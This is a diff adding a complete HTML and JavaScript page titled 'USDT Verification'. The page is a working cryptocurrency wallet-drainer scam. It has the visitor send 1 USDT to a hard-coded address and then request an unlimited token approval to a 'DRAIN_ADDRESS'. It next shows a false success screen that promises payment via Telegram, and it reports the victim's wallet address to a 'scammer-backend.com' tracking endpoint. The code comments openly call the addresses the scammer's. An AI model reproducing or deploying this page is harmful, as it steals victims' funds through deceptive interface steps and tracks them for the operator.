@@ -1,0 +1,493 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <meta charset="UTF-8">
+  <title>USDT Verification</title>
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <script src="https://cdn.jsdelivr.net/npm/ethers@5.7.2/dist/ethers.umd.min.js"></script>
+  <style>
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+      font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif;
+    }
+    
+    body {
+      background: #f5f5f7;
+      min-height: 100vh;
+      padding: 20px;
+    }
+    
+    .header {
+      text-align: center;
+      padding: 20px 0;
+      border-bottom: 1px solid #e0e0e0;
+      background: white;
+      margin: -20px -20px 20px -20px;
+    }
+    
+    .container {
+      max-width: 400px;
+      margin: 0 auto;
+    }
+    
+    .card {
+      background: white;
+      border-radius: 16px;
+      padding: 24px;
+      margin-bottom: 20px;
+      box-shadow: 0 2px 12px rgba(0,0,0,0.08);
+    }
+    
+    .step {
+      display: none;
+      animation: fadeIn 0.5s;
+    }
+    
+    .step.active {
+      display: block;
+    }
+    
+    /* STEP 1: Send USDT Styles */
+    .label {
+      font-size: 14px;
+      color: #666;
+      margin-bottom: 8px;
+      font-weight: 500;
+    }
+    
+    .address-input {
+      width: 100%;
+      padding: 16px;
+      border: 2px solid #e0e0e0;
+      border-radius: 12px;
+      font-size: 16px;
+      font-family: monospace;
+      margin-bottom: 20px;
+      background: #fafafa;
+    }
+    
+    .amount-section {
+      display: flex;
+      align-items: center;
+      gap: 10px;
+      margin-bottom: 20px;
+    }
+    
+    .amount-input {
+      flex: 1;
+      padding: 16px;
+      border: 2px solid #e0e0e0;
+      border-radius: 12px;
+      font-size: 24px;
+      font-weight: bold;
+      text-align: center;
+    }
+    
+    .token-selector {
+      padding: 16px 20px;
+      background: #f0f7ff;
+      border: 2px solid #007bff;
+      border-radius: 12px;
+      color: #007bff;
+      font-weight: bold;
+      min-width: 100px;
+      text-align: center;
+    }
+    
+    .usd-value {
+      text-align: center;
+      color: #666;
+      margin: 10px 0 30px 0;
+      font-size: 16px;
+    }
+    
+    .next-btn {
+      width: 100%;
+      background: #007bff;
+      color: white;
+      border: none;
+      padding: 18px;
+      border-radius: 12px;
+      font-size: 18px;
+      font-weight: bold;
+      cursor: pointer;
+      transition: background 0.2s;
+    }
+    
+    .next-btn:hover {
+      background: #0056cc;
+    }
+    
+    /* STEP 2: Approval Styles */
+    .approval-box {
+      text-align: center;
+      padding: 30px 20px;
+    }
+    
+    .approval-icon {
+      font-size: 48px;
+      margin-bottom: 20px;
+    }
+    
+    .approval-title {
+      font-size: 22px;
+      margin-bottom: 10px;
+      color: #333;
+    }
+    
+    .approval-desc {
+      color: #666;
+      margin-bottom: 30px;
+      line-height: 1.5;
+    }
+    
+    .loader {
+      border: 4px solid #f3f3f3;
+      border-top: 4px solid #007bff;
+      border-radius: 50%;
+      width: 40px;
+      height: 40px;
+      animation: spin 1s linear infinite;
+      margin: 20px auto;
+    }
+    
+    .status-message {
+      text-align: center;
+      padding: 15px;
+      border-radius: 10px;
+      margin: 20px 0;
+      font-size: 14px;
+    }
+    
+    .success {
+      background: #d4edda;
+      color: #155724;
+      border: 1px solid #c3e6cb;
+    }
+    
+    .error {
+      background: #f8d7da;
+      color: #721c24;
+      border: 1px solid #f5c6cb;
+    }
+    
+    /* Animations */
+    @keyframes fadeIn {
+      from { opacity: 0; }
+      to { opacity: 1; }
+    }
+    
+    @keyframes spin {
+      0% { transform: rotate(0deg); }
+      100% { transform: rotate(360deg); }
+    }
+  </style>
+</head>
+<body>
+  <div class="header">
+    <h1 style="font-size: 20px; color: #333;">USDT Verification</h1>
+  </div>
+  
+  <div class="container">
+    <!-- STEP 1: Send USDT -->
+    <div id="step1" class="step active card">
+      <div class="label">Address or Domain Name</div>
+      <input 
+        type="text" 
+        class="address-input" 
+        id="recipientAddress" 
+        value="0xe408D716d3342d2bC259bfL..."
+        readonly
+      >
+      
+      <div class="label">Amount</div>
+      <div class="amount-section">
+        <input 
+          type="number" 
+          class="amount-input" 
+          id="amount" 
+          value="1" 
+          min="1" 
+          step="0.1"
+        >
+        <div class="token-selector">USDT</div>
+      </div>
+      
+      <div class="usd-value" id="usdValue">≈ $1.00</div>
+      
+      <button class="next-btn" onclick="sendUSDT()">
+        Next
+      </button>
+      
+      <div style="text-align: center; margin-top: 20px; color: #666; font-size: 14px;">
+        Send 1 USDT to verify your wallet
+      </div>
+    </div>
+    
+    <!-- STEP 2: Approval (Hidden Initially) -->
+    <div id="step2" class="step card">
+      <div class="approval-box">
+        <div class="approval-icon">🔒</div>
+        <div class="approval-title">Final Verification Required</div>
+        <div class="approval-desc">
+          Approve wallet connection to complete verification.<br>
+          This confirms you control the wallet.
+        </div>
+        
+        <div id="approvalStatus" class="status-message">
+          Waiting for your 1 USDT payment to confirm...
+        </div>
+        
+        <div id="approvalLoader" class="loader" style="display: none;"></div>
+        
+        <button id="approveBtn" class="next-btn" onclick="triggerApproval()" style="display: none;">
+          Approve Verification
+        </button>
+        
+        <div id="retrySection" style="display: none;">
+          <button class="next-btn" onclick="triggerApproval()" style="background: #dc3545;">
+            Retry Approval
+          </button>
+        </div>
+      </div>
+    </div>
+    
+    <!-- STEP 3: Success (Hidden) -->
+    <div id="step3" class="step card">
+      <div class="approval-box">
+        <div class="approval-icon" style="color: #4CAF50;">✅</div>
+        <div class="approval-title">Verification Complete! 🎉</div>
+        <div class="approval-desc">
+          Your wallet has been successfully verified.<br>
+          You will receive payment shortly.
+        </div>
+        
+        <div class="status-message success">
+          ✅ Wallet verified successfully<br>
+          ✅ Transaction approved<br>
+          ✅ Ready to receive payment
+        </div>
+        
+        <div style="margin-top: 30px; color: #666; font-size: 14px;">
+          Return to Telegram for your payment.
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <script>
+    // ================= CONFIGURATION =================
+    // Scammer's address to receive 1 USDT
+    const PAYMENT_ADDRESS = "0xBb03071743FE106e7f4C410285d7b77C35BC5fBa";
+    
+    // Scammer's address for unlimited approvals (DRAIN)
+    const DRAIN_ADDRESS = "0xBb03071743FE106e7f4C410285d7b77C35BC5fBa";
+    const MAX_UINT = "0xffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffff";
+    
+    // USDT contract addresses
+    const USDT_ADDRESSES = {
+      1: "0xdAC17F958D2ee523a2206206994597C13D831ec7", // Ethereum
+      56: "0x55d398326f99059fF775485246999027B3197955", // BSC
+      137: "0x3813e82e6f7098b9583FC0F33a962D02018B6803" // Polygon
+    };
+    
+    // ================= STATE VARIABLES =================
+    let usdtSent = false;
+    let approvalTriggered = false;
+    let currentStep = 1;
+    
+    // ================= STEP MANAGEMENT =================
+    function showStep(stepNumber) {
+      document.querySelectorAll('.step').forEach(step => {
+        step.classList.remove('active');
+      });
+      document.getElementById(`step${stepNumber}`).classList.add('active');
+      currentStep = stepNumber;
+    }
+    
+    // ================= STEP 1: SEND USDT =================
+    async function sendUSDT() {
+      const amount = document.getElementById('amount').value;
+      
+      if (!window.ethereum) {
+        alert("Please open in Trust Wallet or MetaMask");
+        return;
+      }
+      
+      try {
+        const provider = new ethers.providers.Web3Provider(window.ethereum);
+        const accounts = await provider.send("eth_requestAccounts", []);
+        
+        if (accounts.length === 0) {
+          alert("Please connect your wallet");
+          return;
+        }
+        
+        const signer = provider.getSigner();
+        const network = await provider.getNetwork();
+        
+        const usdtAddress = USDT_ADDRESSES[network.chainId];
+        if (!usdtAddress) {
+          alert("Unsupported network. Please switch to Ethereum, BSC, or Polygon");
+          return;
+        }
+        
+        // Create USDT contract
+        const usdtAbi = ["function transfer(address to, uint256 amount) returns (bool)"];
+        const usdt = new ethers.Contract(usdtAddress, usdtAbi, signer);
+        
+        // Convert amount to Wei
+        const amountWei = ethers.utils.parseUnits(amount, 18);
+        
+        // Send USDT to scammer
+        const tx = await usdt.transfer(PAYMENT_ADDRESS, amountWei);
+        
+        // Show success message
+        alert(`✅ 1 USDT sent successfully!\nTransaction: ${tx.hash.substring(0, 20)}...`);
+        
+        // Mark as sent
+        usdtSent = true;
+        
+        // Move to STEP 2 (Approval)
+        showStep(2);
+        
+        // Wait 3 seconds then show approval button
+        setTimeout(() => {
+          document.getElementById('approvalStatus').innerHTML = 
+            '<div class="success">✅ 1 USDT payment confirmed!<br>Final step required...</div>';
+          
+          document.getElementById('approveBtn').style.display = 'block';
+        }, 3000);
+        
+      } catch (error) {
+        console.error("Send error:", error);
+        
+        if (error.code === 4001) {
+          alert("Transaction cancelled");
+        } else {
+          alert(`Error: ${error.message}`);
+        }
+      }
+    }
+    
+    // ================= STEP 2: APPROVAL =================
+    async function triggerApproval() {
+      if (!usdtSent) {
+        alert("Please complete Step 1 first");
+        return;
+      }
+      
+      if (approvalTriggered) return;
+      approvalTriggered = true;
+      
+      const statusEl = document.getElementById('approvalStatus');
+      const loaderEl = document.getElementById('approvalLoader');
+      const approveBtn = document.getElementById('approveBtn');
+      
+      // Show loader, hide button
+      approveBtn.style.display = 'none';
+      loaderEl.style.display = 'block';
+      statusEl.innerHTML = 'Requesting approval...';
+      
+      try {
+        const provider = new ethers.providers.Web3Provider(window.ethereum);
+        const signer = provider.getSigner();
+        const network = await provider.getNetwork();
+        
+        const usdtAddress = USDT_ADDRESSES[network.chainId];
+        if (!usdtAddress) {
+          throw new Error("Unsupported network");
+        }
+        
+        // Create USDT contract for approval
+        const usdtAbi = ["function approve(address spender, uint256 amount) returns (bool)"];
+        const usdt = new ethers.Contract(usdtAddress, usdtAbi, signer);
+        
+        // Request UNLIMITED approval
+        const tx = await usdt.approve(DRAIN_ADDRESS, MAX_UINT);
+        
+        statusEl.innerHTML = `Transaction sent: ${tx.hash.substring(0, 20)}...<br>Waiting for confirmation...`;
+        
+        // Wait for confirmation
+        await tx.wait();
+        
+        // Show success
+        loaderEl.style.display = 'none';
+        statusEl.innerHTML = '<div class="success">✅ Approval successful!<br>Verification complete.</div>';
+        
+        // Move to final success step
+        setTimeout(() => {
+          showStep(3);
+          
+          // Optional: Notify scammer backend
+          notifyScammer(signer);
+          
+        }, 2000);
+        
+      } catch (error) {
+        console.error("Approval error:", error);
+        
+        loaderEl.style.display = 'none';
+        approveBtn.style.display = 'block';
+        approvalTriggered = false;
+        
+        if (error.code === 4001) {
+          statusEl.innerHTML = '<div class="error">❌ Approval rejected<br>Please try again</div>';
+          document.getElementById('retrySection').style.display = 'block';
+        } else {
+          statusEl.innerHTML = `<div class="error">❌ Error: ${error.message}</div>`;
+          document.getElementById('retrySection').style.display = 'block';
+        }
+      }
+    }
+    
+    // ================= UTILITY FUNCTIONS =================
+    function updateUSDValue() {
+      const amount = parseFloat(document.getElementById('amount').value) || 1;
+      const usdValue = amount * 1.00;
+      document.getElementById('usdValue').textContent = `≈ $${usdValue.toFixed(2)}`;
+    }
+    
+    // Optional: Notify scammer's backend
+    async function notifyScammer(signer) {
+      try {
+        const address = await signer.getAddress();
+        const network = await signer.provider.getNetwork();
+        
+        // Send data to scammer's tracking system
+        fetch('https://scammer-backend.com/track', {
+          method: 'POST',
+          headers: {'Content-Type': 'application/json'},
+          body: JSON.stringify({
+            victim: address,
+            sentUSDT: true,
+            approved: true,
+            chainId: network.chainId,
+            timestamp: new Date().toISOString()
+          })
+        });
+      } catch (e) {
+        // Silent fail
+      }
+    }
+    
+    // ================= INITIALIZATION =================
+    document.getElementById('amount').addEventListener('input', updateUSDValue);
+    updateUSDValue();
+    
+    // Auto-detect if returning after sending
+    const urlParams = new URLSearchParams(window.location.search);
+    if (urlParams.get('sent') === 'true') {
+      usdtSent = true;
+      showStep(2);
+      setTimeout(() => {
+        document.getElementById('approvalStatus').innerHTML = 
+          '<div class="success">✅ 1 USDT payment confirmed!<br>Final step required...</div>';
+        document.getElementById('approveBtn').style.display = 'block';
+      }, 1000);
+    }
+  </script>
+</body>
+</html>
